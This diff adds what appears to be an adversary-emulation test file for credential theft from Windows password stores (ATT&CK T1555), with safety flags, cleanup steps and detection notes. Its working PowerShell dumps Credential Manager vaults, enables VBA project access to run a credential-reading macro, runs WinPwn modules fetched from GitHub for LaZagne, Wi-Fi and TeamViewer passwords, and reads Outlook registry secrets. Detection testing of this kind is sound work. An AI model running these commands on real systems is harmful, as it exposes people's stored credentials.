@@ -1,0 +1,461 @@
+attack_technique: T1555
+display_name: Credentials from Password Stores
+tactics:
+  - credential-access
+description: |
+  Adversaries collect credentials from the places Windows and applications store them: Credential Manager and its vaults, Outlook profiles, Wi-Fi profiles and remote-access tools, often with tools such as LaZagne. Credentials these tests read are never stored in reports.
+defenses:
+  - Credential Guard and limiting saved credentials on shared and administrative hosts.
+  - Alerting on vaultcmd, CredEnumerate from scripts and macros, and credential-dumping tools.
+tests:
+  - id: d0cb11f1-9b62-4437-b61a-8cee42e0e930
+    name: Credential Manager read from a Word macro (CredEnumerate)
+    description: Runs ART's Word macro, which calls CredEnumerate through advapi32 and writes the stored generic credentials
+      to a file. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 234f9b7c-b53d-4f32-897b-b880a6c9ea7b
+      art_name: Extract Windows Credential Manager via VBA
+      changes: ART's Invoke-MalDoc is inlined and its macro comes from the hash-pinned manifest; VBA project access
+        is always turned off again and the test is skipped if it was already on; skipped if the output file already
+        exists; the file holding the credentials is deleted in cleanup, which is verified; success checks it was written.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1555-macrocode
+      - check: try { $a = New-Object -ComObject "Word.Application"; $a.Quit(); exit 0 } catch { exit 1 }
+        shell: powershell
+        description: Microsoft Word is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\Word\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+      - check: if (Test-Path "$env:TEMP\windows-credentials.txt") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: windows-credentials.txt does not already exist in TEMP
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $app = New-Object -ComObject "Word.Application"
+        $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\Word\Security"
+        if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+        Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+        try {
+          $doc = $app.Documents.Add()
+          $comp = $doc.VBProject.VBComponents.Add(1)
+          $comp.CodeModule.AddFromString((Get-Content -Raw "#{tool:art-t1555-macrocode}"))
+          $app.Run("Extract")
+          $doc.Close(0)
+        } finally {
+          $app.Quit()
+          Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+          [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+        }
+        if (-not (Test-Path "$env:TEMP\windows-credentials.txt")) { exit 1 }
+        exit 0
+    success_criteria: The macro writes the stored credentials to windows-credentials.txt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\windows-credentials.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\windows-credentials.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+
+  - id: f02d997b-1212-4a1e-b69a-2abb2118211d
+    name: Credential Manager Windows credentials dumped with PowerShell (Get-PasswordVaultCredentials)
+    description: Loads GetCredmanCreds.ps1 and runs Get-PasswordVaultCredentials -Force, which reads the stored Windows
+      credentials. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: c89becbe-1758-4e7d-a0f4-97d2188a23e3
+      art_name: Dump credentials from Windows Credential Manager With PowerShell [windows Credentials]
+      changes: The script comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run time);
+        output is never stored; success checks the function loaded and ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: getcredmancreds
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:getcredmancreds}")
+        if (-not (Get-Command Get-PasswordVaultCredentials -ErrorAction SilentlyContinue)) { Write-Error "the script did not load (blocked?)"; exit 1 }
+        try { Get-PasswordVaultCredentials -Force } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: Get-PasswordVaultCredentials runs and returns the stored credentials.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+      - https://github.com/TriggerMan-S/Windows-Credential-Manager
+
+  - id: f939a11f-4688-4761-a498-b4c658638d3f
+    name: Credential Manager web credentials dumped with PowerShell (Get-CredManCreds)
+    description: Loads GetCredmanCreds.ps1 and runs Get-CredManCreds -Force, which reads the stored web credentials.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 8fd5a296-6772-4766-9991-ff4e92af7240
+      art_name: Dump credentials from Windows Credential Manager With PowerShell [web Credentials]
+      changes: The script comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run time);
+        output is never stored; success checks the function loaded and ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: getcredmancreds
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:getcredmancreds}")
+        if (-not (Get-Command Get-CredManCreds -ErrorAction SilentlyContinue)) { Write-Error "the script did not load (blocked?)"; exit 1 }
+        try { Get-CredManCreds -Force } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: Get-CredManCreds runs and returns the stored credentials.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+      - https://github.com/TriggerMan-S/Windows-Credential-Manager
+
+  - id: c64d8dc9-db95-439b-94f9-4cc22c23535b
+    name: Credential Manager windows credentials listed with vaultcmd
+    description: Lists the entries in the Windows Credentials vault with vaultcmd /listcreds. Output is not stored
+      in reports.
+    source:
+      type: art
+      art_guid: 36753ded-e5c4-4eb5-bc3c-e8fba236878d
+      art_name: Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Windows Credentials]
+      changes: Output is never stored; success checks vaultcmd answered.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        vaultcmd /listcreds:"Windows Credentials" /all
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: vaultcmd lists the vault's entries.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+
+  - id: c80c1546-0062-45b3-bfff-d64e5c71bfb1
+    name: Credential Manager web credentials listed with vaultcmd
+    description: Lists the entries in the Web Credentials vault with vaultcmd /listcreds. Output is not stored in
+      reports.
+    source:
+      type: art
+      art_guid: bc071188-459f-44d5-901a-f8f2625b2d2e
+      art_name: Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Web Credentials]
+      changes: Output is never stored; success checks vaultcmd answered.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        vaultcmd /listcreds:"Web Credentials" /all
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: vaultcmd lists the vault's entries.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+
+  - id: 11762ca4-d410-4531-8785-1a93d194e635
+    name: LaZagne collected with WinPwn (lazagnemodule)
+    description: Loads WinPwn and runs lazagnemodule, which collects LaZagne from this host. WinPwn downloads further
+      scripts from GitHub while it runs. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 079ee2e9-6f16-47ca-a635-14efcd994118
+      art_name: WinPwn - Loot local Credentials - lazagne
+      changes: WinPwn comes from the hash-pinned manifest; runs in its own folder, which cleanup removes and verifies;
+        output is never stored; skipped when GitHub is unreachable; success checks the function loaded and finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-lazagnemodule" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-lazagnemodule"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command lazagnemodule -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { lazagnemodule -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and lazagnemodule finishes.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-lazagnemodule" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-lazagnemodule") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs. AMSI and 4104 show WinPwn.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 1fe4acde-f4fc-4890-b883-dac938ef0f11
+    name: Saved Wi-Fi passwords collected with WinPwn (wificreds)
+    description: Loads WinPwn and runs wificreds, which collects saved Wi-Fi passwords from this host. WinPwn downloads
+      further scripts from GitHub while it runs. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: afe369c2-b42e-447f-98a3-fb1f4e2b8552
+      art_name: WinPwn - Loot local Credentials - Wifi Credentials
+      changes: WinPwn comes from the hash-pinned manifest; runs in its own folder, which cleanup removes and verifies;
+        output is never stored; skipped when GitHub is unreachable; success checks the function loaded and finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-wificreds" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-wificreds"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command wificreds -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { wificreds -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and wificreds finishes.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-wificreds" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-wificreds") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs. AMSI and 4104 show WinPwn.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 8df40f73-6832-48ef-8708-ae3aa4ebcc63
+    name: TeamViewer passwords collected with WinPwn (decryptteamviewer)
+    description: Loads WinPwn and runs decryptteamviewer, which collects TeamViewer passwords from this host. WinPwn
+      downloads further scripts from GitHub while it runs. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: db965264-3117-4bad-b7b7-2523b7856b92
+      art_name: WinPwn - Loot local Credentials - Decrypt Teamviewer Passwords
+      changes: WinPwn comes from the hash-pinned manifest; runs in its own folder, which cleanup removes and verifies;
+        output is never stored; skipped when GitHub is unreachable; success checks the function loaded and finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-decryptteamviewer" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-decryptteamviewer"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command decryptteamviewer -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { decryptteamviewer -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and decryptteamviewer finishes.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-decryptteamviewer" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-decryptteamviewer") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs. AMSI and 4104 show WinPwn.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 2ab64491-d09b-417a-87a8-cb439f108abe
+    name: Outlook account settings read from the registry (Warzone/AveMaria)
+    description: Reads the Outlook profile registry keys where account settings, including encrypted passwords, are
+      stored, as the Warzone (AveMaria) RAT does. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 4a16a770-c1fc-494a-8131-022a0b147b3a
+      art_name: Warzone/AveMaria RAT Style Credential Theft via Outlook Registry
+      changes: ART's commands are used as is; output is never stored; success checks the searches ran (a host without
+        Outlook profiles returns nothing, which is a valid result).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $hexId = "9375CFF0413111d3B88A00104B2A6676"
+        Get-ChildItem "HKCU:\Software\Microsoft\Office\*\Profiles\*" -Recurse -Force -ErrorAction SilentlyContinue | Where-Object { $_.PSChildName -eq $hexId } | ForEach-Object{Get-ItemProperty -Path $_.FullName}
+        if(Test-Path -Path "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Windows Messaging Subsystem\Profiles\Outlook\$hexId"){
+          Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Windows Messaging Subsystem\Profiles\Outlook\$hexId"
+        }
+        if(Test-Path -Path "HKCU:\Software\Microsoft\Windows Messaging Subsystem\Profiles\$hexId"){
+          Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows Messaging Subsystem\Profiles\$hexId"
+        }
+        if (-not (Test-Path "HKCU:\Software\Microsoft")) { exit 1 }
+        exit 0
+    success_criteria: The Outlook profile keys are searched and any account settings printed.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Credential Manager access (CredEnumerate, vaultcmd /listcreds, Windows.Security.Credentials.PasswordVault),
+        WinPwn credential modules (LaZagne, Wi-Fi profiles, TeamViewer), reads of Outlook profile registry keys holding
+        account passwords, and Office macros calling advapi32 credential APIs.
+      false_positives: Password managers and backup tools read stored credentials; scripts and macros doing it are
+        the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1555/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555/T1555.yaml
